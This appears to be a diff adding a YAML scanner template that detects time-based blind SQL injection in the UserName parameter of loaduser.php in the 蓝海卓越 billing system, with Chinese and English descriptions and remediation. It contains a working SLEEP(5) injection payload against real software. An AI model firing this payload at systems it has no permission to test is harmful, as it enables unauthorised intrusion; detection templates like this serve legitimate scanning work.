@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3212
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /ajax/loaduser.php?UserName=1
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /ajax/loaduser.php?UserName=1%27%20AND%20(SELECT%207006%20FROM%20(SELECT(SLEEP(5)))SyZu)%20AND%20%27Qgny%27%3D%27Qgny
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 4000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - sqli
+  - time-based
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 蓝海卓越 计费管理系统loaduser存在SQL注入漏洞
+    Description: |-
+      蓝海卓越计费管理系统loaduser存在SQL注入漏洞
+      基线时间盲注：基线步将延时表达式替换为 0 实测耗时；注入步延时 5 秒；注入趟耗时 ≥ 基线 + 4000ms 即判定。只做延时探测不取数。 依据：截图取证：1716368373510-...-285949.png sqlmap 输出可见 Parameter: UserName (GET)、Type: time-based blind、Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)、Payload UserName=1' AND (SELECT 7006 FROM (SELECT(SLEEP(5)))SyZu) A
+      后端不支持该延时函数、接口需鉴权或网络抖动过大时漏报/偶发误判，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: title=="蓝海卓越计费管理系统" - 特征
+  en:
+    Name: loaduserSQL SQL Injection (Time-based Blind)
+    Description: |-
+      Baseline time-based blind: the baseline step replaces the delay expression with 0; the probe step delays 5 s; >= baseline + 4000 ms confirms it. Delay probing only.
+      Misses when the backend lacks the delay function or the endpoint requires authentication.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: loaduserSQL
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/dp8fzx7t8uhgpsam
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
